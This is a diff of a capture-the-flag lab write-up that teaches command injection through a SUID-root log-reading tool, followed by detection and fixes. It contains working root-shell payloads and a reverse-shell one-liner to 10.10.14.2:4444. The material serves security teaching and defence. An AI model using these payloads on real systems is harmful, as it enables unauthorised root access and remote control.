@@ -1,167 +1,154 @@
-# C01 — Station D: Command Injection in a Custom SUID Tool
+# C01 · Station D — Command Injection in a Custom SUID Binary · ★★☆☆
 
-> **Host:** `hollow-fileproc-01`  ·  **Foothold:** `labuser1 : password123`  ·  **Binary:** `/usr/local/bin/logreader`  ·  **Difficulty:** ★★☆☆
->
-> Chapter 01 index: [[Chapter-01-Overview]]  ·  Previous: [[C01-Station-C-PATH-Hijack]]  ·  Next: [[C01-Station-E-Shared-Object-Hijack]]
+> **Chapter:** [[Chapter-01-Overview]] · **Previous:** [[C01-Station-C-PATH-Hijack]] · **Next:** [[C01-Station-E-Shared-Object-Hijack]]
+> **Host:** `hollow-fileproc-01` · **Target binary:** `/usr/local/bin/logreader` (SUID root)
+> **In one line:** The SUID tool pastes your argument straight into a shell command. We paste in a `;` and bolt on `/bin/bash` — the shell happily runs both commands as root.
 
-A custom root tool reads your input and pastes it straight into a shell command. You hand it a `;`, and the shell runs whatever you put after — as root. This station is the classroom example of **CWE-78: OS Command Injection** living inside a SUID binary.
+> **Jargon kit — skim this once:**
+> - **SUID bit** (`-rws` in `ls -l`) — when this file runs, the process acts as the file's **owner** (root), not the caller (you).
+> - **`argv` / `argv[1]`** — the array of command-line words the program receives. `argv[0]` is the program's own name; `argv[1]` is the first thing *you* typed after it.
+> - **`system(3)`** — a C library function that does **not** run the command directly. It launches `/bin/sh -c "<string>"` and lets the shell parse the string. That's what makes a shell involved at all.
+> - **Shell metacharacter** — a character the shell treats as code, not text: `;` `|` `&&` `||` `$(…)` `` `…` ``. They split, chain, or substitute commands.
+> - **Command injection (CWE-78)** — the bug class where a program pastes user input into a command line, letting the user bolt on commands of their own.
+
+The sudo-script cousin of this bug is [[C03-Station-E-Eval-Injection]] — same root cause (user text parsed as shell code), different privilege source.
 
 ---
 
-## 1. Mission brief (in-world)
+## 1. Mission brief
 
-> Intel sweep of `hollow-fileproc-01` turned up a custom root helper called `logreader` the admins slapped together to let the on-call engineer tail log files without `sudo`. Word is it takes a filename argument and prints the log. You know what admins forget. Get the argument to carry more than a filename, and ride it to root.
-
-If you're unsure what a SUID bit is or why it matters, read [[Chapter-01-Overview]] first — this station assumes that groundwork.
+Hollow's `hollow-fileproc-01` ships with `logreader` — an in-house helper the on-call engineer uses to tail a log file without `sudo`. It's SUID root because `/var/log/*` is otherwise off-limits to normal users. The contractor who wrote it was in a rush and did the obvious thing: build a command string, hand it to `system()`, done. You know what "the obvious thing" usually costs. Get the argument to carry more than a filename, and ride it to root.
 
 ---
 
 ## 2. Recon
 
-Every box, every time: **find what runs as somebody more powerful than you.**
+### 2.1 Find every SUID file
 
 ```bash
-find / -perm -4000 -type f 2>/dev/null
-```
-
-Flags explained:
-
-| Flag | What it means |
-|------|---------------|
-| `/` | Start the search from the filesystem root — walk everything. |
-| `-perm -4000` | Match files whose permission bits **include** `4000` (the SUID bit). The leading dash means "at least these bits set." |
-| `-type f` | Regular files only — skip directories, symlinks, sockets. |
-| `2>/dev/null` | Throw away stderr. `find` yells about unreadable dirs; you don't care. |
-
-Expected output on this box:
-
-```text
-/usr/bin/su
-/usr/bin/sudo
-/usr/bin/mount
-/usr/bin/umount
-/usr/bin/passwd
-/usr/bin/chfn
-/usr/bin/chsh
-/usr/bin/newgrp
-/usr/bin/gpasswd
+labuser1@target-suid:~$ find / -perm -4000 -type f 2>/dev/null
 /usr/local/bin/suid-find
 /usr/local/bin/suid-python
 /usr/local/bin/logstats
-/usr/local/bin/logreader
+/usr/local/bin/logreader       # ← Station D
 /usr/local/bin/report
-```
-
-Everything in `/usr/bin/*` is standard distro furniture. The five oddballs under `/usr/local/bin/` are the planted vulnerabilities — Station D is `logreader`.
-
-Zoom in on it:
-
-```bash
-ls -l /usr/local/bin/logreader
-```
-
-```text
--rwsr-xr-x 1 root root 16248 ... /usr/local/bin/logreader
-```
-
-Decode the perm bits:
-
-| Slot | Chars | Meaning |
-|------|-------|---------|
-| Type | `-` | Regular file. |
-| Owner perms | `rws` | Read, write, execute **and** SUID. That lowercase `s` in the execute slot is the tell — the file runs with the owner's effective UID. |
-| Group perms | `r-x` | Read and execute for the file's group. |
-| Other perms | `r-x` | Read and execute for everyone else. |
-| Owner / Group | `root root` | Owner is root. Combined with SUID, running it gives `euid=0`. |
-
-Now talk to the binary. Start with no arguments to learn how it wants to be called:
-
-```bash
-/usr/local/bin/logreader
-```
-
-```text
-usage: /usr/local/bin/logreader <logfile>
-```
-
-It expects one positional argument. Try a harmless filename:
-
-```bash
-/usr/local/bin/logreader test
-```
-
-```text
-/bin/cat: /var/log/test: No such file or directory
-```
-
-That error is pure gold. The binary is shelling out to `/bin/cat` and prepending `/var/log/` to your input — you just leaked its internal command shape without even opening a disassembler. Confirm it reads a real log:
-
-```bash
-/usr/local/bin/logreader dpkg.log
-```
-
-```text
-2026-11-12 10:14:03 startup packages configure
+/usr/bin/su
+/usr/bin/sudo
+/usr/bin/passwd
 ...
 ```
 
-(If `/var/log/dpkg.log` doesn't exist on your container, `syslog` or `bootstrap.log` works — any real file under `/var/log/`.)
+| Flag | Meaning |
+|---|---|
+| `-perm -4000` | "has at least the SUID bit set" (leading `-` means "at least these bits") |
+| `-type f` | regular files only |
+| `2>/dev/null` | drop "Permission denied" noise |
 
-One more confirmatory step — peek at the constant strings baked into the binary:
+The five binaries under `/usr/local/bin/` are the lab's custom tools. `logreader` is this station.
+
+### 2.2 Confirm SUID root
 
 ```bash
-strings /usr/local/bin/logreader | grep -E 'cat|/var/log|usage'
+labuser1@target-suid:~$ ls -l /usr/local/bin/logreader
+-rwsr-xr-x 1 root root 16248 ... /usr/local/bin/logreader
 ```
 
-```text
+The **`s`** in the owner-execute slot is the SUID bit. Owner is `root`. Running this file bumps the process's identity to root.
+
+### 2.3 Talk to it
+
+Start with no arguments to learn its shape:
+
+```bash
+labuser1@target-suid:~$ /usr/local/bin/logreader
+usage: /usr/local/bin/logreader <logfile>
+```
+
+One positional argument. Try a benign one:
+
+```bash
+labuser1@target-suid:~$ /usr/local/bin/logreader test
+/bin/cat: /var/log/test: No such file or directory
+```
+
+That error is gold. It tells you *how* the binary builds its command: it prepends `/var/log/` to your input and hands the result to `/bin/cat` — you just leaked the whole command shape without touching a disassembler.
+
+Confirm with the strings baked into the binary:
+
+```bash
+labuser1@target-suid:~$ strings /usr/local/bin/logreader | grep -E '/var/log|usage:'
 /bin/cat /var/log/%s
 usage: %s <logfile>
 ```
 
-That `%s` is a `printf`/`snprintf` format specifier. The binary is doing something like `snprintf(cmd, ..., "/bin/cat /var/log/%s", argv[1])` and then handing `cmd` to a shell. Three pieces of evidence — the error message, the strings, the usage line — all point to the same shape.
+Two red-flag words together. `/bin/cat /var/log/%s` is a **format string** — the `%s` is a slot where `argv[1]` gets pasted (via `snprintf`). If that whole line is then run through a shell, anything you pack into `argv[1]` lands verbatim inside a sentence the shell will parse.
+
+Triple-confirmed: the error, the strings, the usage line all point at the same shape.
 
 ---
 
 ## 3. The flaw
 
-`logreader` concatenates your argument directly into a shell command and executes it via `system()` — no quoting, no validation, no escape.
+**`logreader` runs as root, pastes your argument straight into a shell command, and executes it with `system()`** — no quoting, no validation, no escape.
 
 ---
 
-## 4. The exploit
+## 4. The exploit — see it first
 
-The payload is one line. Deliver it with the argument quoted so **your** shell doesn't eat the `;` before it reaches `logreader`:
+### The flow
+
+```mermaid
+flowchart LR
+    A["<b>You run</b><br/>logreader 'x; /bin/bash'"] --> B["<b>kernel</b><br/>SUID + setuid(0)<br/>uid = 0"]
+    B --> C["<b>logreader</b> (uid=0)<br/>snprintf builds:<br/>'/bin/cat /var/log/x; /bin/bash'"]
+    C --> D["<b>system()</b><br/>runs /bin/sh -c '…'<br/>on the full string"]
+    D --> E{"<b>/bin/sh</b> parses<br/>sees ';'<br/>→ TWO commands"}
+    E -->|"cmd 1 (fails, no file)"| F["cat /var/log/x"]
+    E -->|"cmd 2 (runs as root)"| G["<b>/bin/bash</b><br/>root shell"]
+    style A fill:#c0392b,stroke:#e74c3c,stroke-width:3px,color:#ffffff
+    style E fill:#f39c12,stroke:#f1c40f,stroke-width:3px,color:#ffffff
+    style G fill:#27ae60,stroke:#2ecc71,stroke-width:3px,color:#ffffff
+```
+
+### BEFORE / AFTER
 
 ```bash
-/usr/local/bin/logreader 'x; /bin/bash'
-```
+# BEFORE — a benign filename
+labuser1@target-suid:~$ /usr/local/bin/logreader test
+/bin/cat: /var/log/test: No such file or directory
 
-What happens inside the binary:
-
-```text
-cmd = "/bin/cat /var/log/x; /bin/bash"
-system(cmd)
-```
-
-`system()` spawns `/bin/sh -c "/bin/cat /var/log/x; /bin/bash"`. The shell sees two commands joined by `;`. The first (`/bin/cat /var/log/x`) fails loudly — `x` doesn't exist. The second (`/bin/bash`) starts an interactive shell. And because `logreader` has already called `setuid(0); setgid(0);` by then, that shell inherits `uid=0`.
-
-Prove it:
-
-```bash
-id
-```
-
-```text
+# AFTER — add a ';' and bolt on /bin/bash
+labuser1@target-suid:~$ /usr/local/bin/logreader 'x; /bin/bash'
+/bin/cat: /var/log/x: No such file or directory
+root@target-suid:/home/labuser1# id
 uid=0(root) gid=0(root) groups=0(root),1001(labuser1)
 ```
 
-Capture the flag:
+One `;` is the entire exploit. The first command fails harmlessly (no file). The second is your root shell.
+
+### One-line mechanic
+
+**`system("…" + argv[1])` with no quoting = your input is shell code.** The `;` in your argument ends one command; everything after it is a new command the shell runs — and the process is root.
+
+### Full commands
+
+**1. Fire the payload.** Wrap it in **single quotes** so *your* shell doesn't eat the `;` before `logreader` sees it:
 
 ```bash
-cat /root/flag.txt
+labuser1@target-suid:~$ /usr/local/bin/logreader 'x; /bin/bash'
 ```
 
-```text
+**2. Confirm root.**
+
+```bash
+root@target-suid:/home/labuser1# id
+uid=0(root) gid=0(root) groups=0(root),1001(labuser1)
+```
+
+**3. Read the flag.**
+
+```bash
+root@target-suid:/home/labuser1# cat /root/flag.txt
 R2R{su1d_b1ts_are_forever_check_your_perms}
 ```
 
@@ -169,117 +156,106 @@ Done. You are root.
 
 ### Payload variations
 
-Any shell metacharacter that terminates or branches a command works:
+Any shell metacharacter that terminates or branches a command works. Try them until you understand *why*:
 
-```bash
-/usr/local/bin/logreader 'x | /bin/bash'          # pipe
-/usr/local/bin/logreader 'x && /bin/bash'          # chained on success (x fails, so skip)
-/usr/local/bin/logreader 'x || /bin/bash'          # chained on failure (x fails -> shell)
-/usr/local/bin/logreader '$(/bin/bash)'            # command substitution
-/usr/local/bin/logreader '`/bin/bash`'             # backtick command substitution
-```
+| Payload | What the shell does | Works here? |
+|---|---|:-:|
+| `'x; /bin/bash'` | Run `cat`, then run bash (sequence). | yes |
+| `'x \| /bin/bash'` | Pipe `cat`'s output into bash — bash still launches. | yes |
+| `'x && /bin/bash'` | Run bash **only if** `cat` succeeded. `cat` fails → bash skipped. | no |
+| `'x \|\| /bin/bash'` | Run bash **only if** `cat` failed. `cat` fails → bash runs. | yes |
+| `'$(/bin/bash)'` | Command substitution: run bash first, use its output as a filename. | yes |
+| `` '`/bin/bash`' `` | Backtick form, same idea. | yes |
 
-The `;` version is the canonical teaching case because it's the simplest. The important thing is understanding **why** each works — they all push extra tokens into a command line that the vulnerable code trusted to be a filename.
-
-> You might see sources that write `/bin/bash -p` here (keep privileges). That is a reflex from Station A, where `-p` is required. **Not needed here** — see Section 5.
+The `;` form is the canonical teaching case because it's the simplest. The important point is that **every one of these** is a normal shell feature that `system()` cheerfully inherits.
 
 ---
 
-## 5. Why it works (the mechanic)
+## 5. Why it works
+
+**One-line mechanic:** `system()` is a shell call. The shell parses `;`. Your filename is shell code.
 
 Three facts stack to give you root:
 
-1. **SUID + `setuid(0)` fully elevates the process.** The binary ships SUID-root, so its effective UID starts at `0`. The first thing `main()` does is call `setuid(0)` and `setgid(0)` — that promotes the **real** UID and GID to `0` as well. From this point on, every child the process spawns inherits a full root identity with no "drop" to worry about.
-2. **`system()` means `sh -c`.** `system("…")` doesn't just run a program — it hands the string to `/bin/sh -c`. The shell then parses `;`, `|`, `&&`, `$(...)`, backticks, globs, redirections — the whole language.
-3. **Unsanitized concatenation is an injection point.** The binary built the command with `snprintf(cmd, 512, "/bin/cat /var/log/%s", argv[1])`. The `%s` is a string paste, not a quote-safe interpolation. Anything you put in `argv[1]` lands verbatim inside a sentence the shell will parse.
+1. **SUID + `setuid(0)` = fully root.** The binary is SUID root, so on `execve` the kernel sets its effective UID to 0. The binary's first lines are `setuid(0); setgid(0);` — that promotes the **real** UID and GID to 0 too. Every child it spawns is born fully root.
+2. **`system()` always goes through a shell.** `system("…")` is really `fork + exec("/bin/sh", "-c", "…")`. The shell gets the full string and parses it — `;`, `|`, `&&`, `$(…)`, globs, redirections, all of it.
+3. **`snprintf` is a string paste, not a quote-safe interpolation.** The binary builds `/bin/cat /var/log/%s` with `argv[1]` filling the `%s`. Whatever you put in `argv[1]` ends up inside a sentence the shell will run.
 
-Union: your "filename" becomes a second shell command inside a root process.
+Combined: your "filename" becomes a second command inside a root process.
 
 ### Timeline
 
-| Time | Who | What |
-|------|-----|------|
-| T+0 | You (labuser1) | `/usr/local/bin/logreader 'x; /bin/bash'` |
-| T+0 | Kernel | `execve` on `logreader`. Because of the SUID bit, sets process `euid=0` (owner's UID). `ruid` still `1001`. |
-| T+0.001 | `logreader` `main()` | `setuid(0)` promotes `ruid` to `0`. `setgid(0)` promotes `rgid` to `0`. Process is now **fully** root. |
-| T+0.002 | `logreader` | `snprintf` builds `/bin/cat /var/log/x; /bin/bash` into `cmd`. |
-| T+0.003 | `logreader` | `system(cmd)` → `fork()` + `execve("/bin/sh", "-c", cmd)`. Child inherits `uid=0, euid=0`. |
-| T+0.004 | `/bin/sh` | Parses the string. Sees two commands. Runs `/bin/cat /var/log/x` — fails, no such file. |
-| T+0.005 | `/bin/sh` | Runs the second command: `/bin/bash`. Still `uid=0`. Interactive prompt. |
-| T+0.006 | You | `id` says `uid=0(root)`. Read the flag. |
+| T | Who | What |
+|:-:|---|---|
+| 0 | labuser1 | `/usr/local/bin/logreader 'x; /bin/bash'` |
+| 1 | kernel | execs `logreader`; SUID sets **euid=0**; real UID still 1001 |
+| 2 | logreader | `setuid(0); setgid(0);` → **real UID = 0, effective UID = 0**. Fully root. |
+| 3 | logreader | `snprintf` builds `/bin/cat /var/log/x; /bin/bash` |
+| 4 | logreader | `system(cmd)` → fork + exec `/bin/sh -c "/bin/cat /var/log/x; /bin/bash"` |
+| 5 | /bin/sh | parses the string, sees `;`, splits into two commands |
+| 6 | /bin/sh | cmd 1: `cat /var/log/x` → prints the "No such file" error |
+| 7 | /bin/sh | cmd 2: `/bin/bash` → interactive shell, still root |
+| 8 | you | `id` says `uid=0(root)`; read the flag |
 
-Why `-p` isn't needed here (unlike [[C01-Station-A-GTFOBins-find]]): bash drops its effective UID back to the real UID *on startup* only if `euid != ruid`. In Station A, `find` leaves `ruid=1001, euid=0`, so bash without `-p` would drop back to UID 1001. In Station D, `setuid(0)` already made `ruid=0, euid=0` — there's nothing to drop.
+**Why `-p` on bash isn't needed here (unlike [[C01-Station-A-GTFOBins-find]]).** Bash resets its effective UID back to the real UID on startup **only when the two differ**. In Station A, `find` leaves real=1001, effective=0, so bash without `-p` would drop back to UID 1001. In Station D, `setuid(0)` already equalized both to 0 — there's nothing left to drop. Writing `/bin/bash -p` still works; it's just belt-and-braces. Reading the source (or a `strings` dump) tells you which case you're in.
 
 ---
 
 ## 6. Pitfalls
 
-Six real-reader traps:
-
-1. **Forgetting to quote the argument.** `logreader x; /bin/bash` executes `x` in **your** shell first, then runs `logreader` with no args. Always wrap the payload in single quotes.
-2. **Using double quotes with `$(...)` without escaping.** `"x; $(id)"` expands `$(id)` in *your* shell before `logreader` ever sees it. Use `'single quotes'` for anything containing `$`, backticks, or `!`.
-3. **Expecting `bash` without `-p` to always drop privs.** It drops only when `euid != ruid`. Station A needs `-p`; Station D does not — because `logreader` calls `setuid(0)` early, equalizing the UIDs. Reading the source (`strings`, `objdump`, or the C file itself when available) tells you which case you're in.
-4. **Trying `LD_PRELOAD` first.** Reflex says "ship a malicious library, preload it." The loader ignores `LD_PRELOAD` and `LD_LIBRARY_PATH` for SUID binaries (secure-execution mode, `AT_SECURE=1`). That attack belongs to [[C01-Station-E-Shared-Object-Hijack]], and even there it works only because the *RPATH* is baked in, not because of environment variables.
-5. **Assuming a non-interactive shell is useless.** If `logreader` is called over a pipe where no TTY is attached, `/bin/bash` may exit immediately. Upgrade by spawning a login shell, redirecting from `/dev/tty`, or pivoting to a reverse shell: `'x; /bin/bash -c "bash -i >& /dev/tcp/127.0.0.1/4444 0>&1"'`.
-6. **Expecting the exploit to persist across container rebuilds.** `docker compose up -d --build --force-recreate target-suid` wipes the box. Your flag read still counts; next session you start over.
+1. **Forgetting to quote the argument.** `logreader x; /bin/bash` runs `x` in **your own** shell first, then runs `logreader` with no arguments. Always wrap the payload in `'single quotes'`.
+2. **Using double quotes with `$(...)` or backticks.** `"x; $(id)"` expands `$(id)` in *your* shell before `logreader` sees it. For anything containing `$`, backticks, or `!`, use single quotes.
+3. **Reaching for `LD_PRELOAD` first.** Reflex says "ship a malicious library, preload it." The loader ignores `LD_PRELOAD` and `LD_LIBRARY_PATH` on SUID binaries. That attack belongs on [[C01-Station-E-Shared-Object-Hijack]], and even there it works via a baked-in library path, not the environment.
+4. **Thinking a non-interactive shell is useless.** If you got here from something without a terminal attached, `/bin/bash` may exit at once. Pivot to a reverse shell:
+   ```bash
+   /usr/local/bin/logreader 'x; /bin/bash -c "bash -i >& /dev/tcp/10.10.14.2/4444 0>&1"'
+   ```
+5. **Expecting the exploit to persist across rebuilds.** `docker compose up -d --build --force-recreate target-suid` wipes the box. Your flag read still counts; next session, start over.
 
 ---
 
-## 7. Blue team — detect
+## 7. Blue team: detect
 
-### Static review — find the bug in the source
+### Static review — spot it in the source
 
-Shell-string construction next to a shell-exec call is the fingerprint:
+Shell-exec next to string concatenation is the fingerprint:
 
 ```bash
-grep -rnE 'system\(|popen\(|execl?p?\(' /path/to/source 2>/dev/null
+grep -rnE 'system\(|popen\(|execlp?\(' /path/to/source 2>/dev/null
 ```
 
-Flags explained:
-
 | Flag | Meaning |
-|------|---------|
-| `-r` | Recurse into directories. |
-| `-n` | Print line numbers. |
-| `-E` | Extended regex — allows alternation `\|`. |
-| `2>/dev/null` | Drop permission-denied noise. |
+|---|---|
+| `-r` | recurse into subdirectories |
+| `-n` | print line numbers |
+| `-E` | extended regex (lets you use `\|` for alternation) |
 
-Then eye the context. If the call feeds a buffer that got built with `snprintf`, `strcat`, `strcpy`, or `sprintf` from user input, you have an injection. Semgrep catches this too:
+If the string handed to one of those calls is built with `snprintf`, `strcat`, `strcpy`, or `sprintf` from user input, you have an injection. Semgrep catches it too:
 
 ```bash
 semgrep --config p/command-injection /path/to/source
 ```
 
-### Binary-level audit — find the bug without source
+### Binary audit — spot it without source
+
+A SUID binary that both calls a shell *and* embeds a `%s` in a command template is an injection target with very high probability:
 
 ```bash
 for b in $(find / -perm -4000 -type f 2>/dev/null); do
-  if strings "$b" 2>/dev/null | grep -qE '^/bin/(sh|bash|cat|grep).*%[sd]'; then
-    echo "SUSPICIOUS (format-string-to-shell): $b"
-    strings "$b" | grep -E '^/bin/.*%[sd]' | sed 's/^/    /'
-  fi
+  strings "$b" 2>/dev/null | grep -qE '^/bin/.*%[sd]' \
+    && echo "SUSPECT format-string-to-shell: $b"
 done
 ```
 
-A SUID binary that both calls a shell *and* embeds a `%s` in a command template is a near-certain injection target.
+`logreader` lights up because `/bin/cat /var/log/%s` matches.
 
-### Runtime — catch the exploit as it fires
+### Runtime — catch it as it fires
 
-An `auditd` rule on the SUID helper, watching every `execve` it spawns:
+An `auditd` rule on the SUID helper, watching every `execve` that fires from it:
 
-```text
+```
 -a always,exit -F arch=b64 -S execve -F path=/usr/local/bin/logreader -k suid_logreader
 ```
-
-Flags explained:
-
-| Field | Meaning |
-|-------|---------|
-| `-a always,exit` | Audit on syscall exit. |
-| `-F arch=b64` | 64-bit syscall table. |
-| `-S execve` | Watch the `execve` syscall. |
-| `-F path=…` | Restrict to execs *of* this binary. |
-| `-k suid_logreader` | Tag matching records with a searchable key. |
 
 Hunt the tag after an incident:
 
@@ -287,50 +263,43 @@ Hunt the tag after an incident:
 ausearch -k suid_logreader --start today
 ```
 
-A legitimate `logreader` invocation `execve`s `/bin/cat` once. An exploited one `execve`s `/bin/sh`, then `/bin/bash`, then possibly `id`, `cat /root/flag.txt`, `nc`, etc. The anomaly stands out.
+A legitimate `logreader` call execs `/bin/sh` and `cat`, then exits. An exploited one execs `/bin/sh`, then `/bin/bash`, then `id`, `cat /root/flag.txt`, maybe `nc`. The anomaly jumps out.
 
 ---
 
-## 8. Blue team — fix
+## 8. Blue team: fix
 
-### The quick fix (contain, now)
-
-Strip the SUID bit so the vulnerability no longer runs as root:
-
-```bash
-chmod u-s /usr/local/bin/logreader
-ls -l /usr/local/bin/logreader
-```
-
-Expected after:
-
-```text
--rwxr-xr-x 1 root root ... /usr/local/bin/logreader
-```
-
-If the tool isn't needed at all, delete it: `rm /usr/local/bin/logreader`. Confirm ownership is root and that no other user can replace it:
+### Immediate — strip the SUID bit
 
 ```bash
 chown root:root /usr/local/bin/logreader
 chmod 0755 /usr/local/bin/logreader
 ```
 
-### The structural fix (do it right)
+Expected after:
 
-The bug isn't "the SUID bit" — it's "trusting user input into a shell." Fix the code:
+```
+-rwxr-xr-x 1 root root ... /usr/local/bin/logreader
+```
 
-- **Never build shell strings from input.** Replace `system()` with `execve()` and an argument **vector**, so each element is a distinct argv slot the shell can't re-split:
+If the tool isn't needed at all, delete it.
+
+### Structural — fix the code
+
+The bug isn't "the SUID bit" — it's "trusting the caller's text as code." Any one of these kills it:
+
+- **Skip the shell entirely.** Replace `system()` with `execve()` plus an **argument vector**, where each piece is a distinct slot the shell cannot re-split:
   ```c
   char *args[] = { "/bin/cat", path, NULL };
   execve("/bin/cat", args, envp);
   ```
-- **Validate the input against an allow-list.** Reject anything containing `/`, `..`, `;`, `|`, `` ` ``, `$`, `&`, newline, or NUL. Reject anything over N bytes.
-- **Skip the shell entirely.** Use `openat(dirfd, name, O_RDONLY | O_NOFOLLOW)` where `dirfd` is an already-opened handle to `/var/log/`, then `splice`/`sendfile`/`read`+`write` the bytes out. No shell, no `cat`, no injection surface.
-- **Drop privileges the moment you don't need them.** `logreader` only needs root long enough to open the file — after that, call `setresuid(ruid, ruid, ruid)` and permanently drop before touching user input.
+- **Validate the input.** Reject anything containing `/`, `..`, `;`, `|`, `` ` ``, `$`, `&`, newline, or NUL. Reject anything over a sane length.
+- **Don't shell out at all.** Open the file with `openat(dirfd, name, O_RDONLY | O_NOFOLLOW)` where `dirfd` is an already-opened handle to `/var/log/`, then copy the bytes out yourself. No shell, no `cat`, no injection surface.
+- **Drop root as soon as you can.** `logreader` only needs root long enough to open the file. After that, use `setresuid(real, real, real)` so the rest of the program (and any shell it spawns) is a normal user.
 
-### Baseline so this doesn't recur
+### Keep it from recurring
 
-Inventory your SUID surface once, keep the inventory, and diff on every build:
+Inventory the SUID surface once, diff on every build:
 
 ```bash
 find / -perm -4000 -type f 2>/dev/null | sort > /etc/suid.baseline
@@ -338,14 +307,14 @@ find / -perm -4000 -type f 2>/dev/null | sort > /etc/suid.baseline
 diff /etc/suid.baseline <(find / -perm -4000 -type f 2>/dev/null | sort) || fail
 ```
 
-And mount user-writable filesystems `nosuid` — `/home`, `/tmp`, `/var/tmp` — so a planted SUID binary there is inert even if an operator fat-fingers a `chmod`.
+Mount user-writable filesystems `nosuid` (`/home`, `/tmp`, `/var/tmp`) so a planted SUID binary there is inert, even if an operator fat-fingers a `chmod`.
 
 ---
 
 ## 9. What you learned
 
-- **Any shell-exec of a user-controlled string is a command-injection primitive.** The vector doesn't need a web form. `system()`, `popen()`, `execlp()`, Python's `os.system`, Node's `child_process.exec`, shell scripts with unquoted `$VAR`, cron jobs that `source` writable files — same bug class, same payload shape. This same pattern appears in [[C02-Station-A-Writable-Cron-Script]] (code that runs *because* cron runs it) and [[C02-Station-B-Writable-Sourced-Config]] (code smuggled in through a sourced config).
+- **Any shell-exec of user text is a command-injection primitive.** `system()`, `popen()`, Python's `os.system`, Node's `child_process.exec`, shell scripts with unquoted `$VAR`, cron jobs that `source` writable files — same bug class, same payload shape. [[C02-Station-A-Writable-Cron-Script]] and [[C02-Station-B-Writable-Sourced-Config]] hit the same wall from a different angle; [[C03-Station-E-Eval-Injection]] is the sudo-script version.
 - **`system()` is a shell call, not a function call.** If a tool reaches `system()` with any input that originated with a user, assume shell metacharacters work until you've proved otherwise.
-- **SUID + `setuid(0)` = full root.** Because the binary promotes the real UID to 0 before the shell spawns, you don't need bash's `-p`. Compare with [[C01-Station-A-GTFOBins-find]], where `find` never calls `setuid`, so you do. Knowing which case you're in comes from reading the binary, not from reflex.
+- **SUID + `setuid(0)` = full root.** No `-p` on bash needed. Compare [[C01-Station-A-GTFOBins-find]], where `find` never calls `setuid`, so you do. Reading the binary tells you which case you're in.
 - **Fix the shape of the code, not just the bit.** `chmod u-s` closes this one door; replacing `system()` with an `execve` vector closes every door of that shape in the program. See [[SUID-Privesc-Reference]] for the universal remediation table.
-- **Recon speaks louder than exploits.** You decoded Station D from an error message, a `strings` dump, and a usage line — before touching the attack. That habit scales: in bigger engagements, it's how you decide which of twenty candidates is worth popping. The [[Blue-Team-Playbook]] has the detection and baselining rules every defender should ship.
+- **Recon pays.** You decoded the flaw from an error message, a `strings` dump, and a usage line — before firing a single exploit. That habit scales: in bigger engagements, it's how you pick which of twenty candidates is worth the swing. [[Blue-Team-Playbook]] has the detection and baselining rules every defender should ship.
